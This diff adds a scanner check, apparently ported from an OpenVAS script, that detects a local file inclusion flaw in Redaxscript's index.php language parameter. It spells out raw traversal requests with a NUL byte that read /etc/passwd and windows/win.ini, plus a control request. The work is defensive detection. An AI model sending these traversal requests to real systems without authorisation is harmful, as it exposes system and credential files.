@@ -1,0 +1,102 @@
+# Redaxscript 0.2.0 index.php language parameter local file inclusion (no CVE)
+#
+# index.php of Redaxscript 0.2.0 includes the file named by the language parameter; a traversal ending in a NUL byte
+# reads arbitrary files.
+#
+# Detection (QoD 75), under the web root and /redaxscript:
+#   1. The traversal request for etc/passwd (or windows/win.ini) returns the file (the NVT's check).
+#   2. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not reported.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the ../ sequence.
+#
+# Ported from OpenVAS/Greenbone NASL 2009/redaxscript_34476.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.100122); improvement: nonexistent-file control, no version-only report.
+uid: 8b3c5e72-d1a4-4f69-a07e-94b6f2c01d38
+name: "Redaxscript language parameter local file inclusion"
+description: |
+  Redaxscript 0.2.0 includes the file named by the language parameter of index.php without sanitising it, so a
+  traversal sequence ending in a NUL byte reads local files.
+
+  This check requests index.php under the web root and /redaxscript with a traversal to /etc/passwd or
+  windows/win.ini and reports the CMS when the reply holds the file. The same request for a file that cannot exist
+  must not return one. The requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [redaxscript, lfi, php, traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=redaxscript"
+  # OpenVAS/Greenbone NASL 2009/redaxscript_34476.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/redaxscript"]
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php?language=../../../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php?language=../../../../../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'pw.connected || wi.connected'
+    send: "GET {{dir}}/index.php?language=../../../../../../../../../../../../../../../etc/{{g.ctl}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", w);
+      let bad = ereg("root:.*:0:[01]:", c) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Redaxscript language parameter local file inclusion"
+        description: "index.php of Redaxscript returned a local file for a traversal in the language parameter, while the same request for a file that does not exist did not."
+        remediation: "Upgrade Redaxscript to a release that sanitises the language parameter."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/index.php with a traversal in language returned a local file"
+      stop: true
